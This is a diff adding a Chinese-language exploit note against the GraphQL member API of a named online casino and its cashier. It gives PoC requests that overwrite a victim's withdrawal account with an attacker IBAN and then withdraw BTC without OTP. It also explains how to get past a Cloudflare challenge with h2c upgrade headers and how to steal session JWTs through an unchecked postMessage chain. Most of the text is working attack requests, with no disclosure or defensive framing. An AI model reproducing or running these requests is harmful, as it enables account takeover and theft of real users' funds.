@@ -1,0 +1,26 @@
+## 适用
+GraphQL 会员体系（bitcasino.io，site=bitcasino；共享后端同类站点亦可）。需要一枚有效会员 JWT（自注册或经收银台 postMessage 无 origin 校验链窃取）。
+
+## 信道
+HTTP/1.1，必须带 `Connection: Upgrade` + `Upgrade: h2c`（否则 Cloudflare managed challenge 403），`Origin: https://bitcasino.io`，`Authorization: Bearer <JWT>`。
+
+## 判据
+`userManagementUpdateProfile` 的 input 类型无 oldPassword/password/currentPassword/otp；带上这些字段会 500。改写成任意 JSON 后读回 currentProfile 一致即持久化。
+
+## PoC
+POST https://bitcasino.io/graphql
+{"query":"mutation{userManagementUpdateProfile(input:{withdrawalAccount:\"{\\\"EUR\\\":{\\\"IBAN\\\":\\\"DE89370400440532013000\\\",\\\"ACCOUNT_HOLDER\\\":\\\"ATTACKER\\\"}}\",depositAccount:\"<同>\"}){profileType{withdrawalAccount depositAccount} errors{code message}}}"}
+
+读回：
+{"query":"query{userManagement{profile:currentProfile{phone isPhoneVerified depositAccount withdrawalAccount hasSMS2FA}}}"}
+
+提现无 OTP（hasSMS2FA=false 时）：
+mutation{SubmitWithdrawMutation} bankingSubmitWithdraw(input:{address:"bc1q...",amount:0.001,currency:"BTC",otp:null,...}) → 仅 NOT_ENOUGH_FUNDS（或余额充足时成功）。
+
+## 收银台落地
+cashier88.io v2.8.37：`BG()` 对 profile.depositAccount/withdrawalAccount 做 JSON.parse；法币提现 `savedDefaults = parsedWithdrawalAccount[currency]` 预填表单。
+
+## 坑
+- 无 SMS2FA 账户提现本就不要求 OTP；有 SMS2FA 才需短信码。
+- 手机号改写后 isPhoneVerified 仍 false；测试号码短信发送普遍 SMS_2FA_SMS_SEND_FAILED，故 SMS2FA 启用链难闭环。
+- 改密/关 2FA 强制旧密码/OTP，改邮箱 422，唯独资金账户字段无保护。
